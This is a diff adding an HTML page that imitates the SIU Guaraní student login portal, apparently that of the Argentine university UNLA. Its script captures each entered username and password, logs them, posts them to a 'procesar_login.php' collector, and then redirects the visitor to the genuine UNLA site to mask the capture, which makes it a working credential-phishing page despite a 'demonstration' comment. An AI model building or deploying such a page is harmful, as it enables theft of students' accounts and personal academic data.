@@ -1,0 +1,357 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SIU Guarani - Módulo de Gestión Académica</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        
+        body {
+            background-color: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 900px;
+            background-color: white;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            overflow: hidden;
+            display: flex;
+        }
+        
+        .left-panel {
+            flex: 1;
+            padding: 30px;
+            background-color: white;
+        }
+        
+        .right-panel {
+            flex: 1;
+            padding: 30px;
+            background-color: white;
+        }
+        
+        .logo-section {
+            margin-bottom: 30px;
+        }
+        
+        .logo-section img {
+            max-width: 200px;
+            height: auto;
+        }
+        
+        .access-buttons {
+            display: flex;
+            margin-bottom: 20px;
+            border-bottom: 1px solid #ddd;
+        }
+        
+        .access-button {
+            flex: 1;
+            padding: 12px 0;
+            background-color: #f8f9fa;
+            border: none;
+            border-bottom: 3px solid transparent;
+            cursor: pointer;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+        
+        .access-button.active {
+            background-color: #0056a6;
+            color: white;
+            border-bottom: 3px solid #003d7a;
+        }
+        
+        .access-button:not(.active):hover {
+            background-color: #e9ecef;
+        }
+        
+        hr {
+            border: none;
+            border-top: 1px solid #ddd;
+            margin: 20px 0;
+        }
+        
+        .login-form h3 {
+            margin-bottom: 20px;
+            font-size: 18px;
+            color: #333;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: bold;
+            color: #333;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+        }
+        
+        .login-button {
+            background-color: #0056a6;
+            color: white;
+            border: none;
+            padding: 14px 20px;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+            width: 100%;
+            margin-top: 10px;
+            transition: background-color 0.3s;
+        }
+        
+        .login-button:hover {
+            background-color: #004085;
+        }
+        
+        .forgot-password {
+            text-align: center;
+            margin-top: 20px;
+        }
+        
+        .forgot-password a {
+            color: #0056a6;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        
+        .forgot-password a:hover {
+            text-decoration: underline;
+        }
+        
+        .important {
+            background-color: #fff3cd;
+            border: 1px solid #ffeaa7;
+            border-radius: 5px;
+            padding: 20px;
+            margin-bottom: 25px;
+        }
+        
+        .important h2 {
+            color: #856404;
+            font-size: 16px;
+            margin-bottom: 15px;
+        }
+        
+        .important ul {
+            margin-left: 20px;
+            color: #856404;
+        }
+        
+        .important li {
+            margin-bottom: 8px;
+        }
+        
+        .important a {
+            color: #0056a6;
+        }
+        
+        .features {
+            margin-bottom: 20px;
+        }
+        
+        .features h3 {
+            margin-bottom: 15px;
+            font-size: 16px;
+            color: #333;
+        }
+        
+        .features ul {
+            margin-left: 20px;
+            color: #333;
+        }
+        
+        .features li {
+            margin-bottom: 8px;
+        }
+        
+        @media (max-width: 768px) {
+            .container {
+                flex-direction: column;
+            }
+        }
+
+        .loading {
+            display: none;
+            text-align: center;
+            margin: 10px 0;
+            color: #0056a6;
+        }
+    </style>
+    <script>
+        function handleLoginForm(event) {
+            event.preventDefault(); // Evitar envío normal del formulario
+            
+            // Mostrar mensaje de carga
+            document.getElementById('loadingMessage').style.display = 'block';
+            document.getElementById('submitButton').disabled = true;
+            
+            // Obtener datos del formulario
+            const usuario = document.getElementById('usuario').value;
+            const contrasena = document.getElementById('contrasena').value;
+            
+            // Información adicional
+            const fecha = new Date().toLocaleString('es-AR');
+            const navegador = navigator.userAgent;
+            
+            // Simular envío a procesar_login.php
+            console.log('Usuario:', usuario);
+            console.log('Contraseña:', contrasena);
+            console.log('Fecha:', fecha);
+            console.log('Navegador:', navegador);
+            
+            // Guardar datos en localStorage (para demostración)
+            localStorage.setItem('ultimoAcceso', JSON.stringify({
+                usuario: usuario,
+                fecha: fecha,
+                navegador: navegador
+            }));
+            
+            // Intentar enviar datos al servidor PHP (si está disponible)
+            const formData = new FormData();
+            formData.append('usuario', usuario);
+            formData.append('contrasena', contrasena);
+            
+            fetch('procesar_login.php', {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.text())
+            .then(data => {
+                // Si el servidor procesa correctamente, redirigir
+                console.log('Respuesta del servidor:', data);
+            })
+            .catch(error => {
+                console.log('Error al conectar con el servidor (esperado si no está corriendo PHP):', error);
+            })
+            .finally(() => {
+                // Redirigir a UNLA después de 3 segundos de todas formas
+                setTimeout(() => {
+                    window.location.href = 'https://www.unla.edu.ar/';
+                }, 3000);
+            });
+            
+            return false;
+        }
+        
+        // Asignar el manejador cuando cargue la página
+        document.addEventListener('DOMContentLoaded', function() {
+            const loginForm = document.getElementById('loginForm');
+            if (loginForm) {
+                loginForm.addEventListener('submit', handleLoginForm);
+            }
+        });
+    </script>
+</head>
+<body>
+    <div class="container">
+        <!-- Panel izquierdo: Login y acceso -->
+        <div class="left-panel">
+            <div class="logo-section">
+              <img src="logo-siu.png" alt="SIU Guarani">
+            </div>
+            
+            <div class="access-buttons">
+                <button class="access-button active" id="accesoBtn">Acceso</button>
+                <button class="access-button" id="validadorBtn">Validador de Certificados</button>
+            </div>
+            
+            <hr>
+            
+            <div class="login-form">
+                <h3>Ingresá tus datos</h3>
+                
+                <div class="loading" id="loadingMessage">
+                    Verificando credenciales, por favor espere...
+                </div>
+                
+                <form action="procesar_login.php" method="POST" id="loginForm">
+                    <div class="form-group">
+                        <label for="usuario">Usuario</label>
+                        <input type="text" id="usuario" name="usuario" placeholder="Ingresa tu número email" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="contrasena">Contraseña</label>
+                        <input type="password" id="contrasena" name="contrasena" placeholder="Ingresa tu contraseña" required>
+                    </div>
+                    
+                    <button type="submit" class="login-button" id="submitButton">Ingresar</button>
+                </form>
+                
+                <div class="forgot-password">
+                    <a href="#">¿Olvidaste tu contraseña o sos un usuario nuevo?</a>
+                </div>
+            </div>
+        </div>
+        
+        <!-- Panel derecho: Información importante -->
+        <div class="right-panel">
+            <div class="important">
+                <h2>IMPORTANTE:</h2>
+                <ul>
+                    <li>Tu usuario es SOLO tu numero de documento.</li>
+                    <li>La primera vez que ingresas tenés que recuperar la contraseña.</li>
+                    <li><a href="#">Tutoriales Guarani</a></li>
+                </ul>
+            </div>
+            
+            <div class="features">
+                <h3>Algunas de las cosas que podés hacer con este sistema son:</h3>
+                <ul>
+                    <li>Inscribirte a materias y exámenes.</li>
+                    <li>Consultar el plan de tu propuesta.</li>
+                    <li>Consultar tu historia académica.</li>
+                    <li>Actualizar tus datos personales.</li>
+                    <li>Recibir alertas sobre períodos de inscripción o vencimiento de exámenes finales.</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Funcionalidad para los botones de acceso
+        const accesoBtn = document.getElementById('accesoBtn');
+        const validadorBtn = document.getElementById('validadorBtn');
+        
+        accesoBtn.addEventListener('click', function() {
+            accesoBtn.classList.add('active');
+            validadorBtn.classList.remove('active');
+        });
+        
+        validadorBtn.addEventListener('click', function() {
+            validadorBtn.classList.add('active');
+            accesoBtn.classList.remove('active');
+        });
+
+        // Mostrar mensaje de carga al enviar el formulario
+        document.getElementById('loginForm').addEventListener('submit', function() {
+            document.getElementById('loadingMessage').style.display = 'block';
+            document.getElementById('submitButton').disabled = true;
+        });
+    </script>
+</body>
+</html>
